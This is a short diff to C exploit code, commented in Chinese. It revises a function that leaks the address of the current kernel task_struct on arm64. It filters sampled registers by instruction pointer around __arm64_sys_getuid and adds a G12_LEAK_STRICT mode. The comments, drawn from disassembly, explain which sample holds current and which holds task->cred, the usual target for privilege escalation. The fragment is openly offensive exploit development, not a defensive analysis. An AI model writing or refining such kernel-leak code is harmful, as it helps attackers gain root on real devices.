@@ -1182,7 +1182,18 @@ static int leak_current_v4(void)
         {   /* 2162: 两个实测可信采样点：0x1a72580 与 0x28498c（都是 current） */
             uint64_t a2 = g_text + 0x28498cULL;
             int hit = (rs[i].ip >= lo && rs[i].ip < hi) || (off == 0x28498cULL) || (rs[i].ip == a2);
-            if (!hit) continue;
+            /* ★A664: 反汇编确证 __arm64_sys_getuid 的形态：
+             *   +0x00 mrs x8, sp_el0        ; 执行后 x8 = current
+             *   +0x04 ldr x8, [x8, #2040]   ; 执行后 x8 = task->cred (0x7F8)
+             *   +0x08 ldr w8, [x8, #4]      ; cred->uid
+             * ⇒ 只有 **ip == lo+4** 这一点的 x8 才是 current；
+             *   ip == lo 的 x8 是调用方残留值（会被投成假 task）。G12_LEAK_STRICT 只收 lo+4。*/
+            /* ★A665 修正：OFF_SYS_GETUID=0x54c00 指向 adrp（此时 mrs x8,sp_el0 已执行）⇒
+             *   ip == lo      ⇒ x8 = current（task_struct）★ 我们要的
+             *   ip == lo+4    ⇒ x8 = task->cred（那是 cred 泄漏用的点）
+             * 上一版取 lo+4 是反的。*/
+            if (getenv("G12_LEAK_STRICT") && rs[i].ip != lo) continue;
+            if (!hit && !getenv("G12_LEAK_STRICT")) continue;
         }
         in_func++;
         v = rs[i].x8;
